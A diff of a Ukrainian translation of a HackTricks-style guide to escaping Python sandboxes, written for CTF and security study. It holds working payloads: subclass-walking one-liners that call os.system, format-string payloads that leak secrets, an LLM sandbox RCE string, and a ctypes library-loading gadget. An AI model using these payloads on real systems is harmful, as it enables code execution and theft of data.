+Таких модулів багато, і **нам потрібен лише один** , щоб виконувати команди:
 
 ```python
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ][0]["sys"].modules["os"].system("ls")
 ```
 
-Ми можемо зробити те саме з **іншими бібліотеками**, які, як ми знаємо, можна використовувати для **виконання команд**:
+Те саме можна зробити з **іншими бібліотеками** , які, як нам відомо, можна використовувати для **виконання команд**:
 
 ```python
 #os
@@ -634,7 +634,7 @@ defined_func.__class__.__base__.__subclasses__()
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "pdb" in x.__init__.__globals__ ][0]["pdb"].os.system("ls")
 ```
 
-Більше того, ми могли б навіть пошукати, які модулі завантажують шкідливі бібліотеки:
+Крім того, можна навіть пошукати модулі, які завантажують шкідливі бібліотеки:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -655,7 +655,7 @@ pdb:
 """
 ```
 
-Крім того, якщо ви вважаєте, що **інші бібліотеки** можуть **викликати функції для виконання команд**, ми також можемо **фільтрувати за назвами функцій** у можливих бібліотеках:
+Крім того, якщо ви вважаєте, що **інші бібліотеки** можуть **викликати функції для виконання команд**, можна також **відфільтрувати за назвами функцій** у відповідних бібліотеках:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -690,10 +690,10 @@ __builtins__: _ModuleLock, _DummyModuleLock, _ModuleLockManager, ModuleSpec, Fil
 """
 ```
 
-## Рекурсивний пошук Builtins, Globals...
+## <span class="translation-source-anchor" id="recursive-search-of-builtins-globals"></span>Рекурсивний пошук вбудованих об’єктів і глобальних змінних...
 
 > [!WARNING]
-> Це просто **неймовірно**. Якщо ви **шукаєте об’єкт на кшталт globals, builtins, open або чогось іншого**, просто скористайтеся цим скриптом, щоб **рекурсивно знаходити місця, де можна знайти цей об’єкт.**
+> Це просто **неймовірно**. Якщо ви **шукаєте об’єкт на кшталт globals, builtins, open або будь-який інший** , скористайтеся цим скриптом, щоб **рекурсивно знаходити місця, де можна знайти цей об’єкт.**
 
 ```python
 import os, sys # Import these to find more gadgets
@@ -811,16 +811,16 @@ if __name__ == "__main__":
     main()
 ```
 
-Ви можете перевірити результат роботи цього скрипту на цій сторінці:
+Вивід цього скрипту можна переглянути на цій сторінці:
 
 
 {{#ref}}
 https://github.com/carlospolop/hacktricks/blob/master/generic-methodologies-and-resources/python/bypass-python-sandboxes/broken-reference/README.md
 {{#endref}}
 
-## Форматний рядок Python
+## <span class="translation-source-anchor" id="python-format-string"></span>Рядки форматування Python
 
-Якщо ви передаєте Python **рядок**, який буде **форматовано**, можна використовувати `{}` для доступу до **внутрішньої інформації Python**. Наприклад, за допомогою попередніх прикладів можна отримати доступ до globals або builtins.<sup>[[14]](#references)</sup>
+Якщо ви **передаєте** Python **рядок** , який буде **форматовано**, можна використовувати `{}`, щоб отримати доступ до **внутрішньої інформації Python.** Наприклад, за допомогою попередніх прикладів можна отримати доступ до globals або builtins.<sup>[[14]](#references)</sup>
 
 ```python
 # Example from https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/
@@ -842,18 +842,18 @@ st = "{people_obj.__init__.__globals__[CONFIG][KEY]}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Зверніть увагу: до **атрибутів** можна звертатися звичайним способом — через **крапку**, як у `people_obj.__init__`, а до **елемента dict** — через **дужки** без лапок: `__globals__[CONFIG]`
+Зверніть увагу, що до **атрибутів можна звертатися** звичайним способом — через **крапку** , наприклад `people_obj.__init__`, а до **елементів словника** — через **дужки** без лапок: `__globals__[CONFIG]`
 
-Також зверніть увагу, що за допомогою `.__dict__` можна перелічити елементи об’єкта: `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
+Також зверніть увагу, що для переліку елементів об’єкта можна використовувати `.__dict__` `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
 
-Ще одна цікава особливість format strings — можливість **викликати** **функції** **`str`**, **`repr`** і **`ascii`** для зазначеного об’єкта, додавши відповідно **`!s`**, **`!r`** і **`!a`**:
+Ще одна цікава властивість рядків форматування — можливість **викликати** **функції** **`str`**, **`repr`** і **`ascii`** для вказаного об’єкта, додавши відповідно **`!s`**, **`!r`**, **`!a`** :
 
 ```python
 st = "{people_obj.__init__.__globals__[CONFIG][KEY]!a}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Крім того, у класах можна **написати нові форматери**:
+Крім того, у класах можна **створювати власні форматувальники** :
 
 ```python
 class HAL9000(object):
@@ -866,17 +866,17 @@ class HAL9000(object):
 #I'm afraid I can't do that.
 ```
 
-**Більше прикладів** щодо **format** **string** можна знайти на [**https://pyformat.info/**](https://pyformat.info)
+**Більше прикладів** щодо **форматування** **рядків** можна знайти в [**https://pyformat.info/**](https://pyformat.info)
 
 > [!CAUTION]
-> Перегляньте також наступну сторінку з гаджетами, які зч**итують конфіденційну інформацію з внутрішніх об’єктів Python**:
+> Також перегляньте цю сторінку з гаджетами, які зможуть зчитати **конфіденційну інформацію з внутрішніх об’єктів Python**:
 
 
 {{#ref}}
 ../python-internal-read-gadgets.md
 {{#endref}}
 
-### Корисні навантаження для розкриття конфіденційної інформації
+### <span class="translation-source-anchor" id="sensitive-information-disclosure-payloads"></span>Пейлоади для розкриття конфіденційної інформації
 
 ```python
 {whoami.__class__.__dict__}
@@ -894,22 +894,22 @@ x = new_user.User(username='{i.find.__globals__[so].mapperlib.sys.modules[__main
 str(x) # Out: clueless
 ```
 
-### Обхід LLM Jails
+### <span class="translation-source-anchor" id="llm-jails-bypass"></span>Обхід ізоляції LLM
 
-Звідси: [here](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
+Звідси: [тут](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
 
-### Від format до RCE через завантаження бібліотек
+### <span class="translation-source-anchor" id="from-format-to-rce-loading-libraries"></span>Від форматування до RCE через завантаження бібліотек
 
-Згідно з [**челенджем TypeMonkey із цього writeup**](https://corgi.rip/posts/buckeye-writeups/), можна завантажувати довільні бібліотеки з диска, використовуючи вразливість форматного рядка в Python.<sup>[[13]](#references)</sup>
+Згідно з [**завданням TypeMonkey із цього розбору**](https://corgi.rip/posts/buckeye-writeups/), зловживаючи вразливістю форматування рядків у Python, можна завантажувати з диска довільні бібліотеки.<sup>[[13]](#references)</sup>
 
-Нагадування: щоразу, коли в Python виконується дія, запускається певна функція. Наприклад, `2*3` виконає **`(2).mul(3)`**, а **`{'a':'b'}['a']`** буде **`{'a':'b'}.__getitem__('a')`**.
+Нагадаємо: щоразу, коли в Python виконується дія, викликається певна функція. Наприклад, `2*3` виконає **`(2).mul(3)`** , а **`{'a':'b'}['a']`** перетвориться на **`{'a':'b'}.__getitem__('a')`**.
 
-Більше прикладів є в розділі [**Виконання Python без викликів**](#python-execution-without-calls).
+Більше прикладів наведено в розділі [**Виконання коду Python без викликів**](#python-execution-without-calls).
 
-Вразливість форматного рядка в Python не дає змоги виконувати функції (не можна використовувати дужки), тож отримати RCE на кшталт `'{0.system("/bin/sh")}'.format(os)` неможливо.\
-Однак можна використовувати `[]`. Тому, якщо поширена бібліотека Python має метод **`__getitem__`** або **`__getattr__`**, який виконує довільний код, їх можна використати для отримання RCE.
+Уразливість форматування рядків Python не дає змоги викликати функції (не можна використовувати круглі дужки), тому отримати RCE так, як у `'{0.system("/bin/sh")}'.format(os)`, неможливо.\
+Однак можна використовувати `[]`. Тому, якщо в поширеній бібліотеці Python є метод **`__getitem__`** або **`__getattr__`** , який виконує довільний код, можна зловживати ним, щоб отримати RCE.
 
-Шукаючи в Python подібний gadget, автор writeup пропонує цей [**пошуковий запит Github**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Там він знайшов [ось цей](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
+Шукаючи в Python подібний гаджет, автор розбору пропонує цей [**пошуковий запит на GitHub**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code). Там він знайшов [ось це](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
 
 ```python
 class LibraryLoader(object):
@@ -933,22 +933,22 @@ cdll = LibraryLoader(CDLL)
 pydll = LibraryLoader(PyDLL)
 ```
 
-Цей gadget дає змогу **завантажити бібліотеку з диска**. Тому потрібно якимось чином записати або передати на атакований сервер належним чином скомпільовану бібліотеку, яку потрібно завантажити.
+Цей інструмент дає змогу **завантажити бібліотеку з диска**. Тому потрібно якось **записати або завантажити бібліотеку, яку треба завантажити,** на атакований сервер — уже скомпільовану належним чином.
 
 ```python
 '{i.find.__globals__[so].mapperlib.sys.modules[ctypes].cdll[/path/to/file]}'
 ```
 
-У цьому challenge насправді використовується інша вразливість сервера, яка дає змогу створювати довільні файли на диску сервера.
+У цьому завданні фактично використовується інша вразливість сервера, яка дає змогу створювати довільні файли на його диску.
 
-## Аналіз об’єктів Python
+## <span class="translation-source-anchor" id="dissecting-python-objects"></span>Аналіз об’єктів Python
 
 > [!TIP]
-> Якщо хочете **детально вивчити** **байткод Python**, прочитайте цю **чудову** статтю на цю тему: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
+> Якщо хочете **докладно** **дізнатися про байткод Python** , прочитайте цей **чудовий** допис на цю тему: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
 
-У деяких CTF вам можуть надати назву **користувацької функції, у якій міститься flag**, і вам потрібно дослідити **внутрішню будову** **функції**, щоб отримати його.
+У деяких CTF вам можуть повідомити назву **власної функції, у якій міститься прапорець** , і потрібно дослідити **внутрішню будову** **функції** , щоб його отримати.
 
-Ось функція для аналізу:
+Ось функція для дослідження:
 
 ```python
 def get_flag(some_input):
@@ -961,7 +961,7 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-#### dir
+#### <span class="translation-source-anchor" id="dir"></span>каталог
 
 ```python
 dir() #General dir() to find what we have loaded
@@ -970,9 +970,9 @@ dir(get_flag) #Get info tof the function
 ['__call__', '__class__', '__closure__', '__code__', '__defaults__', '__delattr__', '__dict__', '__doc__', '__format__', '__get__', '__getattribute__', '__globals__', '__hash__', '__init__', '__module__', '__name__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'func_closure', 'func_code', 'func_defaults', 'func_dict', 'func_doc', 'func_globals', 'func_name']
 ```
 
-#### globals
+#### <span class="translation-source-anchor" id="globals"></span>глобальні змінні
 
-`__globals__` і `func_globals` (те саме) отримують глобальне середовище. У прикладі можна побачити деякі імпортовані модулі, глобальні змінні та їхній вміст:
+`__globals__` і `func_globals` (те саме) отримують глобальне середовище. У прикладі можна побачити деякі імпортовані модулі, глобальні змінні та їхні оголошені значення:
 
 ```python
 get_flag.func_globals
@@ -983,11 +983,11 @@ get_flag.__globals__
 CustomClassObject.__class__.__init__.__globals__
 ```
 
-[**Дивіться тут інші місця, де можна отримати globals**](#globals-and-locals)
+[**Дивіться тут інші способи отримати глобальні змінні**](#globals-and-locals)
 
-### **Доступ до коду функції**
+### <span class="translation-source-anchor" id="accessing-the-function-code"></span>**Доступ до коду функції**
 
-**`__code__`** і `func_code`: Ви можете **отримати доступ** до цього **атрибута** функції, щоб **отримати об’єкт коду** функції.
+**`__code__`** і `func_code`: ви можете **отримати доступ** до цього **атрибута** функції, щоб **отримати об’єкт коду** функції.
 
 ```python
 # In our current example
@@ -1003,7 +1003,7 @@ dir(get_flag.__code__)
 ['__class__', '__cmp__', '__delattr__', '__doc__', '__eq__', '__format__', '__ge__', '__getattribute__', '__gt__', '__hash__', '__init__', '__le__', '__lt__', '__ne__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'co_argcount', 'co_cellvars', 'co_code', 'co_consts', 'co_filename', 'co_firstlineno', 'co_flags', 'co_freevars', 'co_lnotab', 'co_name', 'co_names', 'co_nlocals', 'co_stacksize', 'co_varnames']
 ```
 
-### Отримання інформації про код
+### <span class="translation-source-anchor" id="getting-code-information"></span>Отримання відомостей про код
 
 ```python
 # Another example
@@ -1051,7 +1051,7 @@ get_flag.__code__.co_code
 'd\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S'
 ```
 
-### **Дизасемблювання функції**
+### <span class="translation-source-anchor" id="disassembly-a-function"></span>**Дизасемблювання функції**
 
 ```python
 import dis
@@ -1081,7 +1081,7 @@ dis.dis(get_flag)
              47 RETURN_VALUE
 ```
 
-Зверніть увагу: **якщо ви не можете імпортувати `dis` у python sandbox**, можна отримати **байткод** функції (`get_flag.func_code.co_code`) і **дизасемблювати** його локально. Ви не побачите вміст завантажуваних змінних (`LOAD_CONST`), але можете здогадатися про них за (`get_flag.func_code.co_consts`), оскільки `LOAD_CONST` також указує зміщення завантажуваної змінної.
+Зверніть увагу: **якщо в пісочниці Python не вдається імпортувати `dis`** , можна отримати **байткод** функції (`get_flag.func_code.co_code`) і **дизасемблювати** його локально. Ви не побачите значення завантажуваних змінних (`LOAD_CONST`), але можете здогадатися про них за допомогою (`get_flag.func_code.co_consts`), оскільки `LOAD_CONST` також вказує зсув завантажуваної змінної.
 
 ```python
 dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S')
@@ -1105,10 +1105,10 @@ dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x0
          47 RETURN_VALUE
 ```
 
-## Компіляція Python
+## <span class="translation-source-anchor" id="compiling-python"></span>Компіляція Python
 
-Тепер уявімо, що якимось чином ви можете **дампнути інформацію про функцію, яку не можете виконати**, але вам **потрібно** її **виконати**.\
-Як у наступному прикладі: ви **можете отримати доступ до об’єкта коду** цієї функції, але, просто прочитавши дизасембльований код, **не знаєте, як обчислити flag** (_уявіть складнішу функцію `calc_flag`_).<sup>[[3]](#references)</sup>
+А тепер уявімо, що вам якось вдалося **отримати дамп відомостей про функцію, яку ви не можете виконати** , але її **потрібно** **виконати** .\
+Як у наведеному нижче прикладі: ви **маєте доступ до об’єкта коду** цієї функції, але, просто прочитавши дизасембльований код, **не зрозумієте, як обчислити прапорець** (_уявіть складнішу функцію `calc_flag`_).<sup>[[3]](#references)</sup>
 
 ```python
 def get_flag(some_input):
@@ -1123,9 +1123,9 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-### Створення об’єкта коду
+### <span class="translation-source-anchor" id="creating-the-code-object"></span>Створення об’єкта коду
 
-Перш за все, нам потрібно знати, **як створити й виконати об’єкт коду**, щоб створити об’єкт для виконання нашої функції, яка стала доступною через leak:
+Перш за все, потрібно знати, **як створити й виконати об’єкт коду** , щоб створити такий об’єкт для виконання витоку нашої функції:
 
 ```python
 code_type = type((lambda: None).__code__)
@@ -1147,7 +1147,7 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 ```
 
 > [!TIP]
-> Залежно від версії Python **параметри** `code_type` можуть мати **інший порядок**. Найкращий спосіб дізнатися порядок параметрів у версії Python, яку ви використовуєте, — виконати:
+> Залежно від версії Python, **параметри** `code_type` можуть мати **інший порядок**. Найкращий спосіб дізнатися порядок параметрів у вашій версії Python — виконати:
 >
 > ```
 > import types
@@ -1155,10 +1155,10 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 > 'code(argcount, posonlyargcount, kwonlyargcount, nlocals, stacksize,\n      flags, codestring, constants, names, varnames, filename, name,\n      firstlineno, lnotab[, freevars[, cellvars]])\n\nCreate a code object.  Not for the faint of heart.'
 > ```
 
-### Відтворення leaked-функції
+### <span class="translation-source-anchor" id="recreating-a-leaked-function"></span>Відтворення функції, що витекла
 
 > [!WARNING]
-> У наступному прикладі ми отримаємо всі дані, необхідні для відтворення функції, безпосередньо з об’єкта коду функції. У **реальному прикладі** всі **значення**, необхідні для виконання функції **`code_type`**, потрібно буде leak.
+> У наступному прикладі ми візьмемо всі дані, необхідні для відтворення функції, безпосередньо з об’єкта коду цієї функції. У **реальному прикладі** всі **значення** , необхідні для виконання функції **`code_type`** , — це те, що **вам потрібно витягти**.
 
 ```python
 fc = get_flag.__code__
@@ -1171,12 +1171,12 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 #ThisIsTheFlag
 ```
 
-### Обхід захистів
+### <span class="translation-source-anchor" id="bypass-defenses"></span>Обхід захисту
 
-У попередніх прикладах на початку цього допису можна побачити, **як виконати будь-який код Python за допомогою функції `compile`**. Це цікаво, оскільки так можна **виконувати цілі скрипти** з циклами та всім іншим **в один рядок** (і те саме можна зробити за допомогою **`exec`**).\
-У будь-якому разі іноді може бути корисно **створити** **скомпільований об’єкт** на локальній машині й виконати його на **CTF-машині** (наприклад, якщо в CTF немає функції `compiled`).
+У попередніх прикладах на початку цієї публікації ви можете побачити, **як виконати будь-який код Python за допомогою функції `compile`**. Це цікаво, адже так можна **виконувати цілі скрипти** з циклами й усім іншим в **одному рядку** (і так само можна зробити за допомогою **`exec`**).\
+Так чи інакше, іноді може бути корисно **створити** **скомпільований об'єкт** на локальній машині й виконати його на **машині CTF** (наприклад, тому що у нас немає функції `compiled` у CTF).
 
-Наприклад, скомпілюймо та вручну виконаймо функцію, яка читає _./poc.py_:
+Наприклад, скомпілюємо й вручну виконаємо функцію, яка читає _./poc.py_:
 
 ```python
 #Locally
@@ -1205,7 +1205,7 @@ codeobj = code_type(0, 0, 3, 64, bytecode, consts, names, (), 'noname', '<module
 function_type(codeobj, mydict, None, None, None)()
 ```
 
-Якщо у вас немає доступу до `eval` або `exec`, можна створити **звичайну функцію**, але прямий виклик зазвичай не спрацює: _конструктор недоступний в обмеженому режимі_. Тому потрібна **функція поза обмеженим середовищем**, щоб викликати цю функцію.
+Якщо ви не можете отримати доступ до `eval` або `exec`, можна створити **належну функцію**, але її прямий виклик зазвичай завершиться помилкою: _конструктор недоступний в обмеженому режимі_. Тож вам потрібна **функція поза обмеженим середовищем, щоб викликати цю функцію.**
 
 ```python
 #Compile a regular print
@@ -1215,9 +1215,9 @@ f = ftype(ctype(1, 1, 1, 67, '|\x00\x00GHd\x00\x00S', (None,), (), ('s',), 'stdi
 f(42)
 ```
 
-## Декомпіляція скомпільованого Python
+## <span class="translation-source-anchor" id="decompiling-compiled-python"></span>Декомпіляція скомпільованого Python-коду
 
-За допомогою таких інструментів, як [**https://www.decompiler.com/**](https://www.decompiler.com), можна **декомпілювати** скомпільований код Python.
+За допомогою таких інструментів, як [**https://www.decompiler.com/**](https://www.decompiler.com), можна **декомпілювати** заданий скомпільований код Python.
 
 **Перегляньте цей посібник**:
 
@@ -1226,12 +1226,12 @@ f(42)
 ../../basic-forensic-methodology/specific-software-file-type-tricks/.pyc.md
 {{#endref}}
 
-## Різне про Python
+## <span class="translation-source-anchor" id="misc-python"></span>Різне про Python
 
-### Assert
+### <span class="translation-source-anchor" id="assert"></span>Перевірити твердження
 
-Під час запуску Python з оптимізаціями та параметром `-O` інструкції assert і будь-який код, що залежить від значення **debug**, видаляються.\
-Отже, перевірки на кшталт наведеної нижче:<sup>[[6]](#references)</sup>
+Під час виконання Python з оптимізаціями, увімкненими параметром `-O`, твердження assert і будь-який код, умова виконання якого залежить від значення **debug**, видаляються.\
+Тому такі перевірки:<sup>[[6]](#references)</sup>
 
 ```python
 def check_permission(super_user):
@@ -1242,28 +1242,28 @@ def check_permission(super_user):
         print(f"\nNot a Super User!!!\n")
 ```
 
-буде обійдено
+будуть обійдені
 
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
 - [1] [Pyjail](https://lbarman.ch/blog/pyjail/)
-- [2] [Втеча з Python Sandbox - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
-- [3] [Втеча з Python sandbox (writeup кваліфікації NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
-- [4] [Втеча з Python 'sandbox'](https://gynvael.coldwind.pl/n/python_sandbox_escape)
-- [5] [eval справді небезпечний](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
-- [6] [Як assertions можуть призвести до злому](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
-- [7] [CVE-2023-33733 (RCE через обчислення виразів у ReportLab rl_safe_eval) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
-- [8] [c53elyas/CVE-2023-33733 PoC і write-up](https://github.com/c53elyas/CVE-2023-33733)
-- [9] [0xdf: University (HTB) – Експлуатація xhtml2pdf/ReportLab CVE-2023-33733 для отримання RCE](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
-- [10] [0xdf: HTB Interpreter – RCE через Mirth Connect XStream, злам Mirth hash і підвищення привілеїв через Flask f-string eval](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
-- [11] [SECCON CTF 2022 Quals: Авторські writeups (англійською)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
-- [12] [Анатомія RCE в LLM - Блог досліджень загроз CyberArk](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
-- [13] [Авторські writeups BuckeyeCTF 2024](https://corgi.rip/posts/buckeye-writeups/)
-- [14] [GeeksforGeeks – Вразливість у str.format() у Python](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
-- [15] [ur4ndom – GCTF 2022 Treebox](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
-- [16] [checkoway.net - Роздуми - Pickle](https://checkoway.net/musings/pickle)
-- [17] [Злам AWS MCP Python Sandbox](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
-- [18] [PEP 634 - Структурне зіставлення шаблонів: специфікація](https://peps.python.org/pep-0634/#class-patterns)
-- [19] [Документація Python - Вбудовані функції: `eval()` і `str()`](https://docs.python.org/3/library/functions.html)
+- [2] [Обхід пісочниці Python — CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
+- [3] [Вихід із пісочниці Python (звіт про кваліфікаційний етап NdH 2013)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
+- [4] [Обхід «пісочниці» Python](https://gynvael.coldwind.pl/n/python_sandbox_escape)
+- [5] [Eval справді небезпечний](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
+- [6] [Як твердження assert можуть призвести до зламу](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
+- [7] [CVE-2023-33733 (віддалене виконання коду через обчислення виразів у ReportLab rl_safe_eval) — NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
+- [8] [c53elyas/CVE-2023-33733 PoC і звіт](https://github.com/c53elyas/CVE-2023-33733)
+- [9] [0xdf: University (HTB) — використання вразливості xhtml2pdf/ReportLab CVE-2023-33733 для отримання віддаленого виконання коду](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
+- [10] [0xdf: HTB Interpreter — віддалене виконання коду через Mirth Connect XStream, злам хешів Mirth і підвищення привілеїв через обчислення f-рядка Flask](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
+- [11] [SECCON CTF 2022 Quals: авторські розв’язання (англійською)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
+- [12] [Анатомія RCE у LLM — блог досліджень загроз CyberArk](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
+- [13] [BuckeyeCTF 2024: авторські розв’язання](https://corgi.rip/posts/buckeye-writeups/)
+- [14] [GeeksforGeeks — вразливість у str.format() у Python](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
+- [15] [ur4ndom — GCTF 2022 Treebox](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
+- [16] [checkoway.net — роздуми — Pickle](https://checkoway.net/musings/pickle)
+- [17] [Злам пісочниці AWS MCP для Python](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
+- [18] [PEP 634 — структурне зіставлення з шаблоном: специфікація](https://peps.python.org/pep-0634/#class-patterns)
+- [19] [Документація Python — вбудовані функції: `eval()` і `str()`](https://docs.python.org/3/library/functions.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
